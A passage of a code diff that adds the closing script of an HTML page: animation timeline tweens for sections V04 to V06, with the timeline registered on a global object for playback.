+				{ scale: 2.3, opacity: 0, rotate: -14 },
+				{ scale: 1, opacity: 1, rotate: -4, duration: 0.38, ease: "power4.in" },
+				27.4,
+			);
+			tl.fromTo(
+				"#c-v04 .v4w",
+				{ opacity: 0, y: 12 },
+				{ opacity: 1, y: 0, duration: 0.4 },
+				27.8,
+			);
+
+			/* V05 */
+			tl.fromTo(
+				"#c-v05 .v5k",
+				{ opacity: 0 },
+				{ opacity: 1, duration: 0.3 },
+				30.1,
+			);
+			tl.fromTo(
+				"#c-v05 .v5h",
+				{ opacity: 0, y: 20 },
+				{ opacity: 1, y: 0, duration: 0.38, stagger: 0.2 },
+				30.2,
+			);
+			tl.fromTo(
+				"#c-v05 .v5b",
+				{ opacity: 0, y: 20 },
+				{ opacity: 1, y: 0, duration: 0.4 },
+				31.0,
+			);
+			tl.fromTo(
+				"#c-v05 .v5f",
+				{ opacity: 0, y: 20 },
+				{ opacity: 1, y: 0, duration: 0.4 },
+				31.6,
+			);
+			tl.fromTo(
+				"#c-v05 .v5n",
+				{ opacity: 0, scale: 0.8 },
+				{ opacity: 1, scale: 1, duration: 0.4, ease: "back.out(2)" },
+				32.3,
+			);
+			tl.fromTo(
+				"#c-v05 .v5x",
+				{ scale: 1.8, opacity: 0, rotate: -10 },
+				{ scale: 1, opacity: 1, rotate: -3, duration: 0.3, ease: "power4.in" },
+				33.4,
+			);
+			tl.fromTo(
+				"#c-v05 .v5h2",
+				{ opacity: 0 },
+				{ opacity: 1, duration: 0.4 },
+				34.0,
+			);
+
+			/* V06 */
+			tl.fromTo(
+				"#c-v06 .v6k",
+				{ opacity: 0 },
+				{ opacity: 1, duration: 0.3 },
+				38.1,
+			);
+			tl.fromTo(
+				"#c-v06 .v6h",
+				{ opacity: 0, scale: 1.06 },
+				{ opacity: 1, scale: 1, duration: 0.5, ease: "power3.out" },
+				38.2,
+			);
+			tl.fromTo(
+				"#c-v06 .v6s",
+				{ scale: 2.2, opacity: 0, rotate: -14 },
+				{ scale: 1, opacity: 1, rotate: -3, duration: 0.34, ease: "power4.in" },
+				39.0,
+			);
+			tl.fromTo(
+				"#c-v06 .v6l",
+				{ opacity: 0, y: 14 },
+				{ opacity: 1, y: 0, duration: 0.35, stagger: 0.2 },
+				39.7,
+			);
+			tl.fromTo(
+				"#c-v06 .v6e",
+				{ opacity: 0 },
+				{ opacity: 1, duration: 0.4 },
+				40.6,
+			);
+
+			window.__timelines["main"] = tl;
+			tl.seek(0);
+		</script>
+	</body>
+</html>
